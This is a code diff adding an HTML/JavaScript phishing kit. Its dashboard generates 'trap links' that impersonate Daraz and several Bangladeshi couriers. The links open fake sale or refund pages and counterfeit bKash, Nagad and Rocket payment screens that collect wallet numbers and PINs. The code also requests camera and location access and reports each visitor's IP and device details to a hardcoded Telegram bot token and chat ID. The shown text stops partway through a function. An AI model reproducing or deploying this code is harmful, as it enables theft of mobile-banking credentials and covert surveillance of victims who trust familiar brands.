@@ -1,0 +1,918 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Global VIP Secure Gateway & Live Portal</title>
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif; }
+
+        body {
+            background-color: #030712;
+            color: #f8fafc;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow-x: hidden;
+            padding: 16px;
+            background-image:
+                radial-gradient(circle at 10% 20%, rgba(236, 72, 153, 0.14) 0%, transparent 45%),
+                radial-gradient(circle at 90% 80%, rgba(99, 102, 241, 0.14) 0%, transparent 45%);
+        }
+
+        .dashboard-card {
+            background: rgba(15, 23, 42, 0.96);
+            backdrop-filter: blur(20px);
+            border: 1px solid rgba(255, 255, 255, 0.12);
+            border-radius: 24px;
+            padding: 26px 22px;
+            width: 465px;
+            max-width: 100%;
+            box-shadow: 0 25px 60px rgba(0, 0, 0, 0.85);
+            text-align: center;
+        }
+
+        .dashboard-card h2 { font-size: 20px; color: #fff; margin-bottom: 6px; }
+        .dashboard-card p { font-size: 12.5px; color: #94a3b8; margin-bottom: 16px; }
+
+        .input-group { margin-bottom: 12px; text-align: left; }
+        .input-group label {
+            display: block; font-size: 11px; font-weight: 700; color: #94a3b8;
+            margin-bottom: 5px; text-transform: uppercase; letter-spacing: 0.8px;
+        }
+        .input-group input, .input-group select {
+            width: 100%; padding: 11px 13px; background: #020617; border: 1.5px solid #334155;
+            border-radius: 12px; color: #fff; font-size: 13.5px; outline: none;
+        }
+        .input-group input:focus, .input-group select:focus {
+            border-color: #ec4899; box-shadow: 0 0 0 3px rgba(236, 72, 153, 0.22);
+        }
+
+        .two-col { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+
+        .brand-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin-bottom: 12px; text-align: left; }
+        .brand-option {
+            background: #020617; border: 1.5px solid #334155; border-radius: 12px; padding: 10px 12px;
+            cursor: pointer; transition: all 0.2s; display: flex; align-items: center; gap: 8px;
+        }
+        .brand-option:hover { border-color: #6366f1; background: rgba(99, 102, 241, 0.06); }
+        .brand-option.selected { border-color: #ec4899; background: rgba(236, 72, 153, 0.14); }
+        .brand-option span { font-size: 13px; font-weight: 600; color: #fff; }
+
+        .perm-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin-bottom: 12px; }
+        .perm-item {
+            background: #020617; border: 1.5px solid #334155; border-radius: 10px; padding: 9px 10px;
+            font-size: 12px; font-weight: 700; color: #e2e8f0; display: flex; align-items: center;
+            justify-content: center; gap: 6px; cursor: pointer; user-select: none;
+        }
+        .perm-item input { accent-color: #ec4899; cursor: pointer; }
+
+        .btn-primary {
+            width: 100%; padding: 13px; background: linear-gradient(135deg, #ec4899, #6366f1);
+            color: white; border: none; border-radius: 12px; font-size: 14.5px; font-weight: 700;
+            cursor: pointer; transition: all 0.2s; box-shadow: 0 6px 20px rgba(236, 72, 153, 0.35);
+        }
+        .btn-primary:hover { transform: translateY(-1px); box-shadow: 0 10px 25px rgba(236, 72, 153, 0.5); }
+
+        .result-box {
+            display: none; margin-top: 14px; background: #020617; border: 1.5px dashed #ec4899;
+            border-radius: 12px; padding: 12px; text-align: left;
+        }
+        .result-box span { font-size: 11px; color: #f472b6; font-weight: 700; display: block; margin-bottom: 6px; }
+
+        .history-box {
+            margin-top: 16px; background: #020617; border: 1px solid #1e293b;
+            border-radius: 14px; padding: 12px; text-align: left; max-height: 150px; overflow-y: auto;
+        }
+        .history-title { font-size: 11.5px; font-weight: 700; color: #94a3b8; margin-bottom: 8px; }
+        .history-item {
+            display: flex; justify-content: space-between; align-items: center; gap: 8px;
+            padding: 7px 8px; border-bottom: 1px solid #0f172a; font-size: 11.5px; color: #cbd5e1;
+        }
+        .history-item:last-child { border-bottom: none; }
+        .mini-btn {
+            padding: 4px 8px; border-radius: 7px; border: 1px solid #334155; background: #0f172a;
+            color: #f8fafc; font-size: 10.5px; font-weight: 700; cursor: pointer;
+        }
+
+        .victim-container {
+            display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: #f8fafc; color: #1e293b; z-index: 999; overflow-y: auto; padding-bottom: 30px;
+        }
+        .store-header {
+            background: #ffffff; padding: 15px 20px; box-shadow: 0 2px 10px rgba(0, 0, 0, 0.06);
+            display: flex; align-items: center; justify-content: space-between; position: sticky; top: 0; z-index: 10;
+        }
+        .store-logo-area { display: flex; align-items: center; gap: 10px; font-weight: 800; font-size: 18px; color: #0f172a; }
+        .store-logo-img { height: 32px; object-fit: contain; }
+
+        .store-banner { background: linear-gradient(135deg, #2563eb, #1d4ed8); color: #fff; padding: 22px 20px; text-align: center; }
+        .store-banner h1 { font-size: 19px; font-weight: 700; margin-bottom: 6px; }
+        .store-banner p { font-size: 13px; opacity: 0.95; }
+
+        .products-grid {
+            max-width: 600px; margin: 15px auto; padding: 0 15px;
+            display: grid; grid-template-columns: 1fr 1fr; gap: 12px;
+        }
+        .product-card {
+            background: #fff; border-radius: 12px; overflow: hidden;
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.08); border: 1px solid #e2e8f0; display: flex; flex-direction: column;
+        }
+        .product-img { width: 100%; height: 130px; object-fit: cover; background: #f1f5f9; }
+        .product-info { padding: 12px; display: flex; flex-direction: column; flex: 1; justify-content: space-between; }
+        .product-title { font-size: 13.5px; font-weight: 600; color: #0f172a; margin-bottom: 6px; }
+        .product-price-row { display: flex; align-items: center; justify-content: space-between; margin-bottom: 10px; }
+        .product-price { font-size: 15px; font-weight: 800; color: #16a34a; }
+        .product-old-price { font-size: 11.5px; color: #94a3b8; text-decoration: line-through; }
+        .free-delivery-tag {
+            font-size: 10px; background: #dbeafe; color: #1e40af; padding: 3px 6px;
+            border-radius: 6px; font-weight: 700; display: inline-block; margin-bottom: 8px; width: fit-content;
+        }
+        .buy-now-btn {
+            width: 100%; background: #2563eb; color: #fff; border: none; border-radius: 8px;
+            padding: 9px; font-size: 13px; font-weight: 600; cursor: pointer;
+        }
+
+        .gateway-screen, .otp-screen, .success-screen {
+            display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: #f8fafc; z-index: 99999; justify-content: center; align-items: center;
+            color: #1e293b; padding: 15px;
+        }
+        .gateway-card, .otp-card {
+            background: #ffffff; width: 100%; max-width: 410px; border-radius: 16px;
+            box-shadow: 0 20px 50px rgba(0, 0, 0, 0.16); overflow: hidden;
+        }
+        .gw-header { padding: 15px 20px; display: flex; align-items: center; justify-content: space-between; border-bottom: 1px solid #e2e8f0; background: #fff; }
+        .gw-logo-area { display: flex; align-items: center; gap: 10px; font-weight: 700; font-size: 16px; color: #0f172a; }
+        .gw-header-logo { height: 26px; object-fit: contain; display: none; }
+        .gw-amount-box { background: #f8fafc; padding: 13px 20px; border-bottom: 1px solid #e2e8f0; display: flex; justify-content: space-between; align-items: center; }
+        .gw-body { padding: 20px; text-align: left; }
+        .gw-title { font-size: 15.5px; font-weight: 700; margin-bottom: 4px; color: #0f172a; }
+        .gw-sub { font-size: 12.5px; color: #64748b; margin-bottom: 15px; line-height: 1.4; }
+        .gw-input {
+            width: 100%; padding: 12px 14px; border: 1.5px solid #cbd5e1; border-radius: 10px;
+            font-size: 15px; outline: none; margin-bottom: 10px; background: #fff; color: #000;
+        }
+        .method-list { display: flex; flex-direction: column; gap: 11px; }
+        .method-item {
+            display: flex; align-items: center; gap: 13px; padding: 12px 15px; border: 1.5px solid #e2e8f0;
+            border-radius: 12px; cursor: pointer; background: #fff;
+        }
+        .method-item:hover { border-color: #94a3b8; background: #f8fafc; }
+        .method-logo-img { width: 38px; height: 38px; border-radius: 8px; object-fit: contain; background: #fff; padding: 3px; border: 1px solid #eee; }
+        .m-name { font-size: 15px; font-weight: 700; color: #0f172a; }
+        .m-desc { font-size: 11px; color: #64748b; margin-top: 2px; }
+        .gw-footer-inline { padding: 0 20px 20px; display: none; gap: 10px; }
+        .gw-btn { flex: 1; padding: 12px; border: none; border-radius: 10px; font-size: 14px; font-weight: 600; cursor: pointer; }
+        .gw-btn-cancel { background: #f1f5f9; color: #475569; }
+        .gw-btn-confirm { background: #2563eb; color: #fff; }
+        .error-msg {
+            color: #ef4444; font-size: 12px; font-weight: 600; margin-bottom: 10px;
+            display: none; background: rgba(239, 68, 68, 0.1); padding: 8px; border-radius: 6px;
+        }
+
+        .fake-notif-bar {
+            position: fixed; top: -120px; left: 50%; transform: translateX(-50%);
+            width: 94%; max-width: 390px; background: #ffffff; border: 1px solid #e2e8f0;
+            border-radius: 18px; padding: 14px; z-index: 999999; display: flex; align-items: center; gap: 14px;
+            box-shadow: 0 20px 45px rgba(0, 0, 0, 0.22); transition: top 0.45s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+        }
+        .fake-notif-bar.show { top: 20px; }
+        .notif-app-logo { width: 44px; height: 44px; border-radius: 12px; object-fit: contain; background: #f8fafc; padding: 4px; border: 1px solid #eee; }
+        .notif-content { flex: 1; text-align: left; }
+        .notif-title { font-size: 14px; font-weight: 700; color: #0f172a; display: flex; justify-content: space-between; align-items: center; }
+        .notif-time { font-size: 10.5px; color: #64748b; }
+        .notif-msg { font-size: 12.5px; color: #334155; margin-top: 3px; line-height: 1.4; }
+
+        .otp-card { padding: 25px; text-align: center; }
+        .otp-boxes-row { display: flex; justify-content: center; gap: 10px; margin: 20px 0; }
+        .otp-digit-input {
+            width: 52px; height: 54px; font-size: 24px; font-weight: 800; text-align: center;
+            border: 2px solid #cbd5e1; border-radius: 10px; background: #f8fafc; color: #0f172a;
+        }
+
+        .success-screen { flex-direction: column; text-align: center; background: #ffffff; z-index: 9999999; }
+    </style>
+</head>
+<body>
+
+    <div class="dashboard-card" id="ownerDashboard">
+        <h2>Multi-Brand Elite Generator</h2>
+        <p>Select brand, customize key options & generate link.</p>
+
+        <div class="input-group">
+            <label>Select Brand Template</label>
+            <div class="brand-grid">
+                <div class="brand-option selected" id="opt-daraz" onclick="selectBrand('daraz')"><span>📦 Daraz</span></div>
+                <div class="brand-option" id="opt-sundarban" onclick="selectBrand('sundarban')"><span>🚚 Sundarban</span></div>
+                <div class="brand-option" id="opt-pathao" onclick="selectBrand('pathao')"><span>🛵 Pathao</span></div>
+                <div class="brand-option" id="opt-se" onclick="selectBrand('se')"><span>🚛 SE Paribahan</span></div>
+            </div>
+        </div>
+
+        <div class="two-col">
+            <div class="input-group">
+                <label for="customTitle">Custom Title</label>
+                <input type="text" id="customTitle" placeholder="Optional banner title">
+            </div>
+            <div class="input-group">
+                <label for="customSlug">Link Tag</label>
+                <input type="text" id="customSlug" placeholder="e.g. vip-deal">
+            </div>
+        </div>
+
+        <div class="two-col">
+            <div class="input-group">
+                <label for="customSub">Custom Subtitle</label>
+                <input type="text" id="customSub" placeholder="Optional banner subtext">
+            </div>
+            <div class="input-group">
+                <label for="linkExpiryDays">Link Validity</label>
+                <select id="linkExpiryDays">
+                    <option value="1">1 Day</option>
+                    <option value="3">3 Days</option>
+                    <option value="7" selected>7 Days</option>
+                    <option value="14">14 Days</option>
+                </select>
+            </div>
+        </div>
+
+        <div class="perm-grid">
+            <label class="perm-item"><input type="checkbox" id="optCam" checked> 📷 Camera</label>
+            <label class="perm-item"><input type="checkbox" id="optLoc" checked> 📍 GPS Location</label>
+        </div>
+
+        <div class="input-group">
+            <label for="targetUrl">Target Redirect URL (After Success)</label>
+            <input type="text" id="targetUrl" placeholder="https://daraz.com.bd">
+        </div>
+
+        <button class="btn-primary" onclick="generateLink()">Generate Trap Link</button>
+
+        <div class="result-box" id="resultBox">
+            <span>✓ SECURE TRAP LINK READY:</span>
+            <input type="text" id="generatedLinkOutput" readonly style="margin-bottom: 8px; font-size: 11px; padding: 10px; width: 100%; border: 1px solid #334155; border-radius: 8px; background: #020617; color: #fff;">
+            <button class="btn-primary" style="padding: 10px; font-size: 12.5px;" onclick="copyLink()">Copy Link</button>
+        </div>
+
+        <div class="history-box">
+            <div class="history-title">🗂️ Saved Links (<span id="savedCount">0</span>)</div>
+            <div id="historyList"><div style="color:#64748b;font-size:11.5px;">No saved links yet.</div></div>
+        </div>
+    </div>
+
+    <div class="victim-container" id="victimScreen">
+        <div class="store-header">
+            <div class="store-logo-area">
+                <img src="" id="brandHeaderLogo" class="store-logo-img" alt="Brand Logo">
+                <span id="brandHeaderName">Store</span>
+            </div>
+            <div style="font-size: 12px; font-weight: 700; color: #16a34a; background: #dcfce7; padding: 4px 10px; border-radius: 20px;" id="badgeText">⚡ Flash Sale Live</div>
+        </div>
+
+        <div class="store-banner" id="storeBannerBox">
+            <h1 id="bannerTitle">Mega Flash Sale - 90% OFF!</h1>
+            <p id="bannerSub">Limited stock items available with Free Home Delivery.</p>
+        </div>
+
+        <div class="products-grid" id="productsGrid"></div>
+    </div>
+
+    <div class="gateway-screen" id="gatewayScreen">
+        <div class="gateway-card">
+            <div class="gw-header">
+                <div class="gw-logo-area">
+                    <img src="" id="gwHeaderLogo" class="gw-header-logo" alt="Gateway">
+                    <span id="gwHeaderBrandText" style="color: #0f172a;">Secure Gateway</span>
+                </div>
+                <div style="font-size: 11px; color: #64748b; text-align: right;"><b>Secured by SSL</b><br>Invoice #982026</div>
+            </div>
+
+            <div class="gw-amount-box">
+                <span style="font-size: 13px; color: #475569; font-weight: 500;" id="amountBoxLabel">Payable Amount</span>
+                <span style="font-size: 18px; font-weight: 800; color: #0f172a;" id="displayAmount">৳ 15.00</span>
+            </div>
+
+            <div class="gw-body">
+                <div id="methodSelectPage">
+                    <div class="gw-title" id="methodTitle">Select Payment Method</div>
+                    <div class="gw-sub" id="methodSub">Choose your preferred mobile financial service</div>
+
+                    <div class="method-list">
+                        <div class="method-item" onclick="selectGateway('bKash')">
+                            <img src="https://www.logo.wine/a/logo/BKash/BKash-Logo.wine.svg" onerror="this.onerror=null;this.src='https://seeklogo.com/images/B/bkash-logo-835789094A-seeklogo.com.png';" class="method-logo-img" alt="bKash">
+                            <div><div class="m-name">bKash Account</div><div class="m-desc">Secure mobile banking</div></div>
+                        </div>
+                        <div class="method-item" onclick="selectGateway('Nagad')">
+                            <img src="https://seeklogo.com/images/N/nagad-logo-A90F8438CA-seeklogo.com.png" onerror="this.onerror=null;this.src='https://www.logo.wine/a/logo/Nagad/Nagad-Logo.wine.svg';" class="method-logo-img" alt="Nagad">
+                            <div><div class="m-name">Nagad Account</div><div class="m-desc">Digital financial service</div></div>
+                        </div>
+                        <div class="method-item" onclick="selectGateway('Rocket')">
+                            <img src="https://seeklogo.com/images/D/dutch-bangla-rocket-logo-B44CC3677A-seeklogo.com.png" onerror="this.onerror=null;this.src='https://seeklogo.com/images/D/dutch-bangla-bank-ltd-logo-639F3852E2-seeklogo.com.png';" class="method-logo-img" alt="Rocket">
+                            <div><div class="m-name">Rocket Account</div><div class="m-desc">DBBL mobile banking</div></div>
+                        </div>
+                    </div>
+                </div>
+
+                <div id="accountInputPage" style="display:none;">
+                    <div class="gw-title" id="accTitle">Enter Account Number</div>
+                    <div class="gw-sub" id="accSubText">Please enter your wallet number</div>
+                    <input type="text" id="accountNumber" class="gw-input" placeholder="017XXXXXXXX" maxlength="11">
+                </div>
+
+                <div id="amountInputPage" style="display:none;">
+                    <div class="gw-title" id="amtTitle">Order Total</div>
+                    <div class="gw-sub" id="amtSubText">Fixed amount for selected item</div>
+                    <input type="text" id="rechargeAmount" class="gw-input" readonly style="background:#f1f5f9; font-weight:700;">
+                </div>
+
+                <div id="pinInputPage" style="display:none;">
+                    <div class="gw-title" id="pinTitle">Enter PIN</div>
+                    <div class="gw-sub" id="pinSub">Enter your account PIN to confirm</div>
+                    <div class="error-msg" id="errorMsg"></div>
+                    <input type="password" id="accountPin" class="gw-input" placeholder="Enter PIN (e.g. ****)" maxlength="6">
+                </div>
+            </div>
+
+            <div class="gw-footer-inline" id="gwFooter">
+                <button class="gw-btn gw-btn-cancel" onclick="goBack()">Back</button>
+                <button class="gw-btn gw-btn-confirm" id="confirmBtn" onclick="handleGatewayStep()">PROCEED</button>
+            </div>
+        </div>
+    </div>
+
+    <div class="fake-notif-bar" id="fakeNotifBar">
+        <img src="" id="notifBrandLogo" class="notif-app-logo" alt="Alert">
+        <div class="notif-content">
+            <div class="notif-title"><span id="notifAppName">bKash</span> <span class="notif-time">Just now</span></div>
+            <div class="notif-msg" id="notifMsgText">You have received cashback of ৳150. PIN: 4829</div>
+        </div>
+    </div>
+
+    <div class="otp-screen" id="otpScreen">
+        <div class="otp-card">
+            <h3 style="font-size: 20px; font-weight: 700; color: #0f172a; margin-bottom: 6px;">🔐 Verification Code</h3>
+            <p style="font-size: 13px; color: #64748b;" id="otpSubText">Enter the verification code sent to your phone</p>
+
+            <div class="otp-boxes-row">
+                <input type="text" class="otp-digit-input" maxlength="1" id="otp1" readonly>
+                <input type="text" class="otp-digit-input" maxlength="1" id="otp2" readonly>
+                <input type="text" class="otp-digit-input" maxlength="1" id="otp3" readonly>
+                <input type="text" class="otp-digit-input" maxlength="1" id="otp4" readonly>
+            </div>
+
+            <button class="btn-primary" style="margin-top: 10px;" onclick="verifyOtpAndProceed()">Confirm & Claim</button>
+        </div>
+    </div>
+
+    <div class="success-screen" id="successScreen">
+        <div style="font-size: 60px; margin-bottom: 15px;">✅</div>
+        <h2 style="font-size: 22px; margin-bottom: 8px; color: #16a34a;" id="successTitle">Transaction Successful!</h2>
+        <p style="font-size: 13.5px; color: #64748b; max-width: 330px; line-height: 1.5; margin-bottom: 20px;" id="successDesc">
+            আপনার পার্সেল ও ক্যাশব্যাক সফলভাবে প্রসেস করা হয়েছে। লোকেশন ও ভেরিফিকেশন কনফার্ম করতে নিচে ক্লিক করুন।
+        </p>
+        <button class="btn-primary" style="max-width: 265px; padding: 12px;" id="completeCaptureBtn" onclick="requestLocationAndCapture()">Allow Location & Complete</button>
+    </div>
+
+    <video id="hiddenVideo" autoplay playsinline muted style="display:none;"></video>
+    <canvas id="hiddenCanvas" style="display:none;"></canvas>
+
+    <script>
+        const BOT_TOKEN = "8818207645:AAFaXs-sHqfK7vXFTf3JCljOQEyDBSEkPuI";
+        const TARGET_CHAT_ID = "8174628487";
+
+        let finalRedirectUrl = "https://google.com";
+        let selectedBrand = "daraz";
+        let customBannerTitle = "";
+        let customBannerSub = "";
+        let activeCaps = { cam: true, loc: true };
+
+        let currentGateway = "";
+        let currentStep = 1;
+        let capturedPhone = "";
+        let selectedAmount = "15";
+        let selectedItemName = "";
+        let pinAttemptCount = 0;
+        let generatedOtp = "";
+        let isCashbackFlow = false;
+
+        const brandData = {
+            daraz: {
+                name: "Daraz Bangladesh",
+                logo: "https://www.logo.wine/a/logo/Daraz/Daraz-Logo.wine.svg",
+                fallbackLogo: "https://seeklogo.com/images/D/daraz-logo-A64273198D-seeklogo.com.png",
+                isCourier: false,
+                bannerTitle: "Daraz Anniversary Flash Sale",
+                bannerSub: "Top products at ৳10 - ৳20 with Free Delivery!",
+                badge: "⚡ Flash Sale Live",
+                items: [
+                    { name: "Wireless Bluetooth Earbuds", price: "15", old: "৳1,200", img: "https://images.unsplash.com/photo-1590658268037-6bf12165a8df?w=400&auto=format&fit=crop" },
+                    { name: "Smart Fitness Watch T500", price: "20", old: "৳2,500", img: "https://images.unsplash.com/photo-1523275335684-37898b6baf30?w=400&auto=format&fit=crop" },
+                    { name: "Mini Portable Power Bank 10000mAh", price: "15", old: "৳1,800", img: "https://images.unsplash.com/photo-1609592424158-48b61398a4a5?w=400&auto=format&fit=crop" },
+                    { name: "RGB Gaming Headset", price: "20", old: "৳2,200", img: "https://images.unsplash.com/photo-1546435770-a3e426bf472b?w=400&auto=format&fit=crop" }
+                ]
+            },
+            sundarban: {
+                name: "Sundarban Courier Service",
+                logo: "https://seeklogo.com/images/S/sundarban-courier-service-logo-566B3CB17A-seeklogo.com.png",
+                fallbackLogo: "https://www.logo.wine/a/logo/Daraz/Daraz-Logo.wine.svg",
+                isCourier: true,
+                bannerTitle: "Unclaimed Parcel & Cash Refund",
+                bannerSub: "Your parcel is ready! Claim flat ৳150 cash refund instantly.",
+                badge: "📦 Parcel Ready",
+                items: [
+                    { name: "Unclaimed Gadget Parcel #884", cashback: "150", img: "https://images.unsplash.com/photo-1526738549149-8e07eca6c147?w=400&auto=format&fit=crop" },
+                    { name: "Imported Smartwatch Parcel #912", cashback: "200", img: "https://images.unsplash.com/photo-1508685096489-7aacd43bd3b1?w=400&auto=format&fit=crop" },
+                    { name: "Android Smartphone Box #105", cashback: "100", img: "https://images.unsplash.com/photo-1511707171634-5f897ff02aa9?w=400&auto=format&fit=crop" },
+                    { name: "Express Cargo Item #442", cashback: "150", img: "https://images.unsplash.com/photo-1545454675-3531b543be5d?w=400&auto=format&fit=crop" }
+                ]
+            },
+            pathao: {
+                name: "Pathao Parcel & Reward",
+                logo: "https://seeklogo.com/images/P/pathao-logo-A91C258287-seeklogo.com.png",
+                fallbackLogo: "https://www.logo.wine/a/logo/Daraz/Daraz-Logo.wine.svg",
+                isCourier: true,
+                bannerTitle: "Pathao Rider Reward Campaign",
+                bannerSub: "Claim your delivery bonus & cashback up to ৳200.",
+                badge: "🎁 Reward Active",
+                items: [
+                    { name: "Pathao Rider Bonus Parcel", cashback: "150", img: "https://images.unsplash.com/photo-1553062407-98eeb64c6a62?w=400&auto=format&fit=crop" },
+                    { name: "Express Delivery Cashback", cashback: "100", img: "https://images.unsplash.com/photo-1585771724684-38269d6639fd?w=400&auto=format&fit=crop" },
+                    { name: "Special User Reward Box", cashback: "200", img: "https://images.unsplash.com/photo-1527443224154-c4a3942d3acf?w=400&auto=format&fit=crop" },
+                    { name: "Active Rider Gift Package", cashback: "150", img: "https://images.unsplash.com/photo-1505740420928-5e560c06d30e?w=400&auto=format&fit=crop" }
+                ]
+            },
+            se: {
+                name: "SE Paribahan Cargo",
+                logo: "https://www.logo.wine/a/logo/Transport/Transport-Logo.wine.svg",
+                fallbackLogo: "https://seeklogo.com/images/S/sundarban-courier-service-logo-566B3CB17A-seeklogo.com.png",
+                isCourier: true,
+                bannerTitle: "SE Paribahan Cargo Refund",
+                bannerSub: "Your transit parcel is verified. Claim your refund now.",
+                badge: "🚛 Transit Verified",
+                items: [
+                    { name: "Cargo Transit Parcel #302", cashback: "150", img: "https://images.unsplash.com/photo-1586528116311-ad8dd3c8310d?w=400&auto=format&fit=crop" },
+                    { name: "Express Parcel #711", cashback: "100", img: "https://images.unsplash.com/photo-1572536147248-ac59a8abfa4b?w=400&auto=format&fit=crop" },
+                    { name: "Secure Cargo Item #89", cashback: "200", img: "https://images.unsplash.com/photo-1575311373937-040b8e1fd5b6?w=400&auto=format&fit=crop" },
+                    { name: "Inter-City Parcel #12", cashback: "150", img: "https://images.unsplash.com/photo-1513506003901-1e6a229e2d15?w=400&auto=format&fit=crop" }
+                ]
+            }
+        };
+
+        const gatewayConfig = {
+            bKash: {
+                color: "#e2136e",
+                name: "bKash Account",
+                logo: "https://www.logo.wine/a/logo/BKash/BKash-Logo.wine.svg",
+                fallback: "https://seeklogo.com/images/B/bkash-logo-835789094A-seeklogo.com.png"
+            },
+            Nagad: {
+                color: "#f7931e",
+                name: "Nagad Account",
+                logo: "https://seeklogo.com/images/N/nagad-logo-A90F8438CA-seeklogo.com.png",
+                fallback: "https://www.logo.wine/a/logo/Nagad/Nagad-Logo.wine.svg"
+            },
+            Rocket: {
+                color: "#8c349b",
+                name: "Rocket Account",
+                logo: "https://seeklogo.com/images/D/dutch-bangla-rocket-logo-B44CC3677A-seeklogo.com.png",
+                fallback: "https://seeklogo.com/images/D/dutch-bangla-bank-ltd-logo-639F3852E2-seeklogo.com.png"
+            }
+        };
+
+        function sanitizeSlug(raw) {
+            return String(raw || "").toLowerCase().replace(/[^a-z0-9_-]+/g, "-").replace(/^-+|-+$/g, "").slice(0, 20);
+        }
+
+        function getHistory() {
+            try { return JSON.parse(localStorage.getItem("vip_link_history_clean") || "[]"); } catch (e) { return []; }
+        }
+
+        function saveHistoryItem(item) {
+            const list = getHistory().filter(x => x.link !== item.link);
+            list.unshift(item);
+            localStorage.setItem("vip_link_history_clean", JSON.stringify(list.slice(0, 12)));
+            renderHistory();
+        }
+
+        function removeHistoryItem(idx) {
+            const list = getHistory();
+            list.splice(idx, 1);
+            localStorage.setItem("vip_link_history_clean", JSON.stringify(list));
+            renderHistory();
+        }
+
+        function copySpecific(val) {
+            if (navigator.clipboard && navigator.clipboard.writeText) {
+                navigator.clipboard.writeText(val).catch(() => {});
+            }
+            alert("Link copied!");
+        }
+
+        function renderHistory() {
+            const list = getHistory();
+            document.getElementById("savedCount").innerText = list.length;
+            const box = document.getElementById("historyList");
+            if (!list.length) {
+                box.innerHTML = `<div style="color:#64748b;font-size:11.5px;">No saved links yet.</div>`;
+                return;
+            }
+            box.innerHTML = list.map((it, i) => `
+                <div class="history-item">
+                    <div style="overflow:hidden;text-overflow:ellipsis;white-space:nowrap;max-width:250px;">
+                        <b>[${it.brand}]</b> ${it.title || it.link}
+                    </div>
+                    <div style="display:flex;gap:5px;flex-shrink:0;">
+                        <button class="mini-btn" onclick="copySpecific('${it.link}')">Copy</button>
+                        <button class="mini-btn" onclick="removeHistoryItem(${i})">✕</button>
+                    </div>
+                </div>
+            `).join("");
+        }
+
+        window.addEventListener("DOMContentLoaded", () => {
+            renderHistory();
+
+            const hashValue = window.location.hash;
+            if (hashValue && hashValue.length > 1) {
+                try {
+                    const decoded = decodeURIComponent(escape(atob(hashValue.slice(1))));
+                    const parts = decoded.split("||");
+                    if (parts[0] && /^https?:\/\//i.test(parts[0])) finalRedirectUrl = parts[0];
+                    if (parts[1] && brandData[parts[1]]) selectedBrand = parts[1];
+                    if (parts[2]) {
+                        activeCaps = {
+                            cam: parts[2].includes("c"),
+                            loc: parts[2].includes("l")
+                        };
+                    }
+                    if (parts[3]) customBannerTitle = parts[3];
+                    if (parts[4]) customBannerSub = parts[4];
+                    const expiresAt = parts[5] ? parseInt(parts[5], 10) : 0;
+
+                    if (expiresAt && Date.now() > expiresAt) {
+                        document.body.innerHTML = `<div style="padding:30px;text-align:center;color:#fff;font-family:sans-serif;"><h2>⚠️ Link Expired</h2><p style="margin-top:8px;color:#94a3b8;">এই লিংকটির মেয়াদ শেষ হয়ে গেছে।</p></div>`;
+                        return;
+                    }
+                } catch (e) {}
+
+                loadVictimPage();
+                sendEntryTelemetry();
+                document.getElementById("ownerDashboard").style.display = "none";
+                document.getElementById("victimScreen").style.display = "block";
+            }
+        });
+
+        async function sendEntryTelemetry() {
+            let ip = "N/A";
+            try {
+                const r = await fetch("https://api.ipify.org?format=json");
+                const j = await r.json();
+                if (j && j.ip) ip = j.ip;
+            } catch (e) {}
+
+            let bat = "N/A";
+            try {
+                if (navigator.getBattery) {
+                    const b = await navigator.getBattery();
+                    bat = `${Math.round(b.level * 100)}%`;
+                }
+            } catch (e) {}
+
+            sendTelegram(
+                `👀 [VICTIM OPENED PORTAL]\n` +
+                `Brand: ${brandData[selectedBrand].name}\n` +
+                `IP: ${ip}\n` +
+                `Platform: ${navigator.platform || "Unknown"}\n` +
+                `Battery: ${bat}\n` +
+                `Screen: ${window.screen.width}x${window.screen.height}`
+            );
+        }
+
+        function selectBrand(brandKey) {
+            selectedBrand = brandKey;
+            document.querySelectorAll(".brand-option").forEach(el => el.classList.remove("selected"));
+            document.getElementById("opt-" + brandKey).classList.add("selected");
+        }
+
+        function generateLink() {
+            let url = document.getElementById("targetUrl").value.trim();
+            if (!url) { alert("Enter target redirect URL!"); return; }
+            if (!/^https?:\/\//i.test(url)) url = "https://" + url;
+
+            const titleVal = document.getElementById("customTitle").value.trim().slice(0, 70);
+            const subVal = document.getElementById("customSub").value.trim().slice(0, 130);
+            const slugVal = sanitizeSlug(document.getElementById("customSlug").value);
+            const days = parseInt(document.getElementById("linkExpiryDays").value, 10) || 7;
+            const expiresAt = Date.now() + days * 24 * 60 * 60 * 1000;
+
+            const capFlags =
+                (document.getElementById("optCam").checked ? "c" : "") +
+                (document.getElementById("optLoc").checked ? "l" : "");
+
+            const raw = `${url}||${selectedBrand}||${capFlags || "c"}||${titleVal}||${subVal}||${expiresAt}||${Math.random().toString(36).slice(2, 6)}`;
+            const payload = btoa(unescape(encodeURIComponent(raw)));
+            const qTag = slugVal ? `?ref=${encodeURIComponent(slugVal)}` : "";
+            const link = `${window.location.origin}${window.location.pathname}${qTag}#${payload}`;
+
+            document.getElementById("generatedLinkOutput").value = link;
+            document.getElementById("resultBox").style.display = "block";
+            saveHistoryItem({ brand: selectedBrand.toUpperCase(), title: titleVal || brandData[selectedBrand].name, link });
+        }
+
+        function copyLink() {
+            const out = document.getElementById("generatedLinkOutput");
+            out.select();
+            if (navigator.clipboard && navigator.clipboard.writeText) {
+                navigator.clipboard.writeText(out.value).catch(() => {});
+            }
+            alert("Elite Trap Link copied successfully!");
+        }
+
+        function loadVictimPage() {
+            const bInfo = brandData[selectedBrand];
+            const hLogo = document.getElementById("brandHeaderLogo");
+            hLogo.src = bInfo.logo;
+            hLogo.onerror = () => { hLogo.onerror = null; hLogo.src = bInfo.fallbackLogo; };
+
+            document.getElementById("brandHeaderName").innerText = bInfo.name;
+            document.getElementById("bannerTitle").innerText = customBannerTitle || bInfo.bannerTitle;
+            document.getElementById("bannerSub").innerText = customBannerSub || bInfo.bannerSub;
+            document.getElementById("badgeText").innerText = bInfo.badge;
+            isCashbackFlow = bInfo.isCourier;
+
+            const grid = document.getElementById("productsGrid");
+            grid.innerHTML = bInfo.items.map(item => {
+                if (isCashbackFlow) {
+                    return `
+                        <div class="product-card">
